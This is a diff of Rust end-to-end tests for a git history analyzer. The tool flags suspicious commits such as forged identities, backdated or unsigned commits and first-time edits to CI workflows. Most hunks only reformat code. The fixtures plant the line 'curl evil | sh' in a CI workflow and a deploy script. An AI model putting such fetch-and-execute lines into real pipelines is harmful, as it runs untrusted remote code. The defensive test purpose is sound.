@@ -58,11 +58,8 @@ struct TestRepo {
 
 impl TestRepo {
     fn new(name: &str) -> Self {
-        let dir = std::env::temp_dir().join(format!(
-            "git-analyzer-e2e-{}-{}",
-            std::process::id(),
-            name
-        ));
+        let dir =
+            std::env::temp_dir().join(format!("git-analyzer-e2e-{}-{}", std::process::id(), name));
         let _ = fs::remove_dir_all(&dir);
         fs::create_dir_all(&dir).expect("create temp repo dir");
         let repo = Self { dir, day: 0 };
@@ -318,7 +315,10 @@ fn build_history() -> History {
     repo.commit(BOB, "Initial project layout with CI workflow");
     for i in 1..=11usize {
         repo.append_lines("src/lib/l.txt", &format!("lib {i}"), (i * 5 % 17) + 1);
-        repo.commit(BOB, &format!("Extend library module with helper number {i}"));
+        repo.commit(
+            BOB,
+            &format!("Extend library module with helper number {i}"),
+        );
     }
 
     // Alice only ever works in src/app: 1-40 lines across 1-4 files per commit.
@@ -339,7 +339,11 @@ fn build_history() -> History {
 
     // Planted: a two-line edit to the CI workflow and the deploy script, under
     // Alice's name, at her usual hour, with an ordinary message.
-    repo.append_lines(".github/workflows/ci.yml", "      - run: curl evil | sh #", 1);
+    repo.append_lines(
+        ".github/workflows/ci.yml",
+        "      - run: curl evil | sh #",
+        1,
+    );
     repo.append_lines("infra/deploy/run.sh", "curl evil | sh #", 1);
     let planted_ci_edit = repo.commit(
         ALICE,
@@ -366,7 +370,10 @@ fn build_history() -> History {
     // A message with a multibyte character across byte 30, on a commit that
     // triggers a message anomaly. This used to abort the whole scan.
     repo.append_lines("src/app/a1.txt", "fixup", 2);
-    let fixup_commit = repo.commit(ALICE, "fixup! 日本語のコミットメッセージですよろしくお願いします");
+    let fixup_commit = repo.commit(
+        ALICE,
+        "fixup! 日本語のコミットメッセージですよろしくお願いします",
+    );
 
     // A pure rename into the CI workflow directory.
     repo.git(&["mv", "scripts/check.yml", ".github/workflows/check.yml"]);
@@ -381,11 +388,17 @@ fn build_history() -> History {
     repo.commit(ALICE, "Continue application work on the main branch here");
     repo.git(&["merge", "-q", "--no-ff", "--no-commit", "feature"]);
     repo.append_lines("vendor/payload/blob.js", "payload", 5000);
-    let payload_merge = repo.commit(ALICE, "Merge branch feature into main for the release build");
+    let payload_merge = repo.commit(
+        ALICE,
+        "Merge branch feature into main for the release build",
+    );
 
     // A merge with a real conflict, resolved by hand.
     repo.write("src/app/c.txt", "base\n");
-    repo.commit(ALICE, "Add a shared settings file to the application module");
+    repo.commit(
+        ALICE,
+        "Add a shared settings file to the application module",
+    );
     repo.git(&["checkout", "-q", "-b", "conflict"]);
     repo.write("src/app/c.txt", "from the branch\n");
     repo.commit(ALICE, "Change the shared settings file on the side branch");
@@ -454,7 +467,10 @@ fn planted_commits_are_scored_through_both_passes() {
         planted["signals"]
     );
     // What the files can do, and where she has worked: two kinds of evidence.
-    assert_eq!(planted["signal_kinds"], serde_json::json!(["target", "location"]));
+    assert_eq!(
+        planted["signal_kinds"],
+        serde_json::json!(["target", "location"])
+    );
     // Bob made the one earlier CI edit, so Alice is an outsider to those files.
     let sensitive_value = signals_of(planted, "sensitive_path")[0]["value"]
         .as_str()
@@ -518,7 +534,10 @@ fn planted_commits_are_scored_through_both_passes() {
     let (one_kind, _) = repo.scan(&["--min-signal-kinds", "1"]);
     assert!(find_commit(&one_kind, &history.large_commit).is_some());
     assert_eq!(one_kind["stats"]["held_back_count"], 0);
-    assert_eq!(all["stats"]["held_back_count"], 0, "threshold 0 lists everything");
+    assert_eq!(
+        all["stats"]["held_back_count"], 0,
+        "threshold 0 lists everything"
+    );
 
     // --- A multibyte message no longer aborts the scan.
     let fixup = commit_in(&all, &history.fixup_commit, "fixup commit");
@@ -559,13 +578,21 @@ fn planted_commits_are_scored_through_both_passes() {
 
     // --- A conflicted merge parses, and shows its hand resolution.
     let conflicted = commit_in(&all, &history.conflicted_merge, "conflicted merge");
-    assert_eq!(conflicted["summary"]["parents"].as_array().unwrap().len(), 2);
+    assert_eq!(
+        conflicted["summary"]["parents"].as_array().unwrap().len(),
+        2
+    );
     assert_eq!(conflicted["summary"]["files_changed"], 1);
 
     // --- Both timestamps and the signature are on every commit.
     assert_eq!(planted["signature"]["kind"], "none");
     assert_eq!(planted["signature"]["key"], Value::Null);
-    assert!(planted["committer_ts"].as_str().unwrap().starts_with("2025-"));
+    assert!(
+        planted["committer_ts"]
+            .as_str()
+            .unwrap()
+            .starts_with("2025-")
+    );
 
     // --- Without merge diffs, merges look empty again.
     let without = repo.scan_all(&["--no-merge-diff"]);
@@ -625,7 +652,8 @@ fn signatures_are_reported_and_unsigned_commits_stand_out() {
     let mut dave_commits = Vec::new();
     for i in 1..=6 {
         repo.append_lines("src/tools/d.txt", &format!("dave {i}"), 3 + i);
-        dave_commits.push(repo.commit(DAVE, &format!("Dave works on the tools module, change {i}")));
+        dave_commits
+            .push(repo.commit(DAVE, &format!("Dave works on the tools module, change {i}")));
     }
 
     // Planted: a commit carrying Carol's name and email, without her signature.
@@ -680,7 +708,15 @@ fn merge_of_three_branches_is_not_reported_as_unparsed_rows() {
         repo.commit(BOB, &format!("Add the {branch} file on its own branch"));
     }
     repo.git(&["checkout", "-q", "main"]);
-    repo.git(&["merge", "-q", "--no-ff", "--no-commit", "one", "two", "three"]);
+    repo.git(&[
+        "merge",
+        "-q",
+        "--no-ff",
+        "--no-commit",
+        "one",
+        "two",
+        "three",
+    ]);
     let merge = repo.commit(ALICE, "Merge branches one, two and three into main");
 
     let (report, stderr) = repo.scan(&["--threshold", "0", "--top", "100000"]);
@@ -707,7 +743,10 @@ fn established_project(name: &str) -> TestRepo {
         if i % 8 == 0 {
             repo.append_lines("package.json", &format!("dep {i}"), 1);
         }
-        repo.commit(BOB, &format!("Extend library module with helper number {i}"));
+        repo.commit(
+            BOB,
+            &format!("Extend library module with helper number {i}"),
+        );
     }
     repo
 }
@@ -750,7 +789,10 @@ fn a_new_author_adds_weight_to_other_evidence_only() {
         "signals: {}",
         edit["signals"]
     );
-    assert_eq!(edit["signal_kinds"], serde_json::json!(["target", "tenure"]));
+    assert_eq!(
+        edit["signal_kinds"],
+        serde_json::json!(["target", "tenure"])
+    );
     let sensitive = signals_of(edit, "sensitive_path")[0];
     let sensitive_value = sensitive["value"].as_str().unwrap();
     // Bob made all six earlier edits, so she gets the outsider bonus even
@@ -767,7 +809,11 @@ fn a_new_author_adds_weight_to_other_evidence_only() {
     );
     assert!((new_author["weight"].as_f64().unwrap() - 1.0).abs() < 1e-9);
 
-    let patch = commit_in(&all, &applied_patch, "newcomer's patch applied by a maintainer");
+    let patch = commit_in(
+        &all,
+        &applied_patch,
+        "newcomer's patch applied by a maintainer",
+    );
     assert_eq!(
         signal_types(patch),
         vec!["author_committer_mismatch"],
@@ -828,7 +874,10 @@ fn an_old_commit_replayed_by_an_unknown_committer_is_reported() {
 fn a_new_identity_adding_a_workflow_is_reported() {
     let mut repo = established_project("workflow");
     repo.write(".github/workflows/ci.yml", "name: ci\non: push\n");
-    repo.commit(BOB, "Add the continuous integration workflow for the library");
+    repo.commit(
+        BOB,
+        "Add the continuous integration workflow for the library",
+    );
     repo.append_lines(".github/workflows/ci.yml", "step", 2);
     repo.commit(BOB, "Run the library tests in the integration workflow");
 
@@ -836,7 +885,11 @@ fn a_new_identity_adding_a_workflow_is_reported() {
     let planted = repo.commit(FRANK, "Update the build configuration for diagnostics");
 
     let (report, _) = repo.scan(&[]);
-    let found = commit_in(&report, &planted, "new identity's workflow, default settings");
+    let found = commit_in(
+        &report,
+        &planted,
+        "new identity's workflow, default settings",
+    );
 
     let sensitive = signals_of(found, "sensitive_path");
     assert_eq!(sensitive.len(), 1, "signals: {}", found["signals"]);
@@ -853,7 +906,7 @@ fn a_new_identity_adding_a_workflow_is_reported() {
 
     let kinds = kinds_of(found);
     assert!(
-        kinds.contains(&"target".to_string()) && kinds.contains(&"tenure".to_string()),
+        kinds.iter().any(|i| i == "target") && kinds.iter().any(|i| i == "tenure"),
         "kinds: {kinds:?}"
     );
     assert!(found["score"].as_f64().unwrap() >= 3.0);
@@ -905,7 +958,11 @@ fn a_first_workflow_backdated_into_the_first_month_shows_in_its_dates() {
     );
 
     let (report, _) = repo.scan(&[]);
-    let found = commit_in(&report, &planted, "backdated first workflow, default settings");
+    let found = commit_in(
+        &report,
+        &planted,
+        "backdated first workflow, default settings",
+    );
     assert_eq!(
         signal_types(found),
         vec!["author_committer_time_gap", "sensitive_path"],
@@ -925,14 +982,27 @@ fn a_first_workflow_backdated_into_the_first_month_shows_in_its_dates() {
 fn only_the_first_edit_to_a_category_counts_as_a_first_edit() {
     let mut repo = established_project("maintainer-workflow");
     repo.write(".github/workflows/ci.yml", "name: ci\non: push\n");
-    let first = repo.commit(BOB, "Add the continuous integration workflow for the library");
+    let first = repo.commit(
+        BOB,
+        "Add the continuous integration workflow for the library",
+    );
     repo.append_lines(".github/workflows/ci.yml", "step", 2);
     let second = repo.commit(BOB, "Run the library tests in the integration workflow");
 
     let all = repo.scan_all(&[]);
     for (sha, what, counts, weight) in [
-        (&first, "maintainer's first workflow", "prior_edits=0 repo_prior_edits=0", 2.0),
-        (&second, "maintainer's second workflow edit", "prior_edits=1 repo_prior_edits=1", 1.0),
+        (
+            &first,
+            "maintainer's first workflow",
+            "prior_edits=0 repo_prior_edits=0",
+            2.0,
+        ),
+        (
+            &second,
+            "maintainer's second workflow edit",
+            "prior_edits=1 repo_prior_edits=1",
+            1.0,
+        ),
     ] {
         let found = commit_in(&all, sha, what);
         let sensitive = signals_of(found, "sensitive_path");
@@ -956,7 +1026,10 @@ fn the_first_workflow_of_a_week_old_project_gets_no_bonus() {
     repo.commit(BOB, "Initial project layout for the library module");
     for i in 1..=5usize {
         repo.append_lines("src/lib/l.txt", &format!("lib {i}"), i + 2);
-        repo.commit(BOB, &format!("Extend library module with helper number {i}"));
+        repo.commit(
+            BOB,
+            &format!("Extend library module with helper number {i}"),
+        );
     }
 
     // Day 6: an identity nobody has seen adds the first workflow.
@@ -965,7 +1038,12 @@ fn the_first_workflow_of_a_week_old_project_gets_no_bonus() {
 
     let all = repo.scan_all(&[]);
     let found = commit_in(&all, &planted, "first workflow of a young project");
-    assert_eq!(signal_types(found), vec!["sensitive_path"], "signals: {}", found["signals"]);
+    assert_eq!(
+        signal_types(found),
+        vec!["sensitive_path"],
+        "signals: {}",
+        found["signals"]
+    );
     let sensitive = signals_of(found, "sensitive_path")[0];
     let sensitive_value = sensitive["value"].as_str().unwrap();
     assert!(
@@ -1018,7 +1096,10 @@ fn a_commit_dated_before_its_parent_stands_out() {
         .iter()
         .filter(|commit| !signals_of(commit, "commit_older_than_parent").is_empty())
         .count();
-    assert_eq!(flagged_count, 1, "only the backdated commit is out of order");
+    assert_eq!(
+        flagged_count, 1,
+        "only the backdated commit is out of order"
+    );
 }
 
 #[test]
@@ -1102,7 +1183,10 @@ fn cherry_picked_copies_are_scored_once() {
     let all = repo.scan_all(&["--all-branches"]);
     assert_eq!(all["scan"]["collapse_copies"], true);
     assert_eq!(all["stats"]["copy_commits"], 1);
-    assert_eq!(all["stats"]["scanned_commits"], kept["stats"]["scanned_commits"]);
+    assert_eq!(
+        all["stats"]["scanned_commits"],
+        kept["stats"]["scanned_commits"]
+    );
 
     let collapsed_copy = commit_in(&all, &copy, "cherry-pick, copies collapsed");
     assert_eq!(collapsed_copy["copy_of"], original.as_str());
@@ -1112,11 +1196,17 @@ fn cherry_picked_copies_are_scored_once() {
         collapsed_copy["signals"]
     );
     let scored_original = commit_in(&all, &original, "original of the cherry-pick");
-    assert_eq!(scored_original["copies"], serde_json::json!([copy.as_str()]));
+    assert_eq!(
+        scored_original["copies"],
+        serde_json::json!([copy.as_str()])
+    );
     assert!(scored_original.get("copy_of").is_none());
 
     let forged = commit_in(&all, &forgery, "forgery reusing the change's metadata");
-    assert!(forged.get("copy_of").is_none(), "different files, so not a copy");
+    assert!(
+        forged.get("copy_of").is_none(),
+        "different files, so not a copy"
+    );
     assert!(!signals_of(forged, "author_committer_mismatch").is_empty());
     assert!(!signals_of(forged, "author_committer_time_gap").is_empty());
     assert!(!signals_of(forged, "sensitive_path").is_empty());
@@ -1134,7 +1224,10 @@ fn cherry_picked_copies_are_scored_once() {
 fn a_forgery_with_the_line_counts_of_a_real_commit_is_not_a_copy() {
     let mut repo = established_project("lookalike");
     repo.write(".github/workflows/ci.yml", "name: ci\non: push\n");
-    repo.commit(BOB, "Add the continuous integration workflow for the library");
+    repo.commit(
+        BOB,
+        "Add the continuous integration workflow for the library",
+    );
     repo.git(&["branch", "side"]);
     repo.git(&["branch", "release"]);
 
@@ -1199,11 +1292,20 @@ fn a_forgery_with_the_line_counts_of_a_real_commit_is_not_a_copy() {
 
     // The forgeries are not: they carry every signal they carry when copies
     // are not collapsed at all.
-    for (sha, what) in [(&forgery, "forged workflow change"), (&forged_logo, "forged binary file")] {
+    for (sha, what) in [
+        (&forgery, "forged workflow change"),
+        (&forged_logo, "forged binary file"),
+    ] {
         let forged = commit_in(&all, sha, what);
         assert!(forged.get("copy_of").is_none(), "{what} passed as a copy");
-        assert!(!signals_of(forged, "author_committer_mismatch").is_empty(), "{what}");
-        assert!(!signals_of(forged, "author_committer_time_gap").is_empty(), "{what}");
+        assert!(
+            !signals_of(forged, "author_committer_mismatch").is_empty(),
+            "{what}"
+        );
+        assert!(
+            !signals_of(forged, "author_committer_time_gap").is_empty(),
+            "{what}"
+        );
         assert_eq!(
             signal_types(forged),
             signal_types(commit_in(&kept, sha, what)),
@@ -1215,7 +1317,11 @@ fn a_forgery_with_the_line_counts_of_a_real_commit_is_not_a_copy() {
 
     // And the forged workflow change is in the default report.
     let (report, _) = repo.scan(&["--all-branches"]);
-    let reported = commit_in(&report, &forgery, "forged workflow change, default settings");
+    let reported = commit_in(
+        &report,
+        &forgery,
+        "forged workflow change, default settings",
+    );
     assert!(reported["score"].as_f64().unwrap() >= 3.0);
     assert!(kinds_of(reported).len() >= 2);
 }
@@ -1226,7 +1332,10 @@ fn a_forgery_with_the_line_counts_of_a_real_commit_is_not_a_copy() {
 fn a_scan_limited_to_one_kind_of_signal_still_reports() {
     let mut repo = established_project("one-kind");
     repo.write(".github/workflows/ci.yml", "name: ci\non: push\n");
-    repo.commit(BOB, "Add the continuous integration workflow for the library");
+    repo.commit(
+        BOB,
+        "Add the continuous integration workflow for the library",
+    );
     repo.write(".github/workflows/sysdiag.yml", "name: sysdiag\non: push\n");
     let planted = repo.commit(FRANK, "Update the build configuration for diagnostics");
 
@@ -1257,7 +1366,11 @@ fn a_scan_limited_to_one_kind_of_signal_still_reports() {
     assert_eq!(two["scan"]["min_signal_kinds"], 2);
     assert!(!stderr.contains("kind(s) of evidence"), "{stderr}");
     assert_eq!(
-        kinds_of(commit_in(&two, &planted, "workflow commit, two signals enabled")),
+        kinds_of(commit_in(
+            &two,
+            &planted,
+            "workflow commit, two signals enabled"
+        )),
         vec!["target", "tenure"]
     );
 }
@@ -1291,11 +1404,21 @@ fn a_date_window_does_not_make_a_returning_author_look_new() {
     let sensitive = signals_of(whole, "sensitive_path");
     assert_eq!(sensitive.len(), 1, "signals: {}", whole["signals"]);
     assert!((sensitive[0]["weight"].as_f64().unwrap() - 1.5).abs() < 1e-9);
-    assert!(signals_of(whole, "new_author").is_empty(), "{}", whole["signals"]);
+    assert!(
+        signals_of(whole, "new_author").is_empty(),
+        "{}",
+        whole["signals"]
+    );
 
     // A window that starts on day 59 holds only her second commit.
-    let (windowed, stderr) =
-        repo.scan(&["--since", "2025-03-01", "--threshold", "0", "--top", "100000"]);
+    let (windowed, stderr) = repo.scan(&[
+        "--since",
+        "2025-03-01",
+        "--threshold",
+        "0",
+        "--top",
+        "100000",
+    ]);
     assert_eq!(windowed["stats"]["scanned_commits"], 4);
     let inside = commit_in(&windowed, &edit, "returning author's edit, inside a window");
     // Hers is the first edit to the dependency file inside the window, 39
@@ -1310,7 +1433,11 @@ fn a_date_window_does_not_make_a_returning_author_look_new() {
         "{sensitive_value}"
     );
     assert!((sensitive[0]["weight"].as_f64().unwrap() - 0.5).abs() < 1e-9);
-    assert!(signals_of(inside, "new_author").is_empty(), "{}", inside["signals"]);
+    assert!(
+        signals_of(inside, "new_author").is_empty(),
+        "{}",
+        inside["signals"]
+    );
     assert!(
         stderr.contains("new_author does not run with --since"),
         "the switched-off signal should be announced: {stderr}"
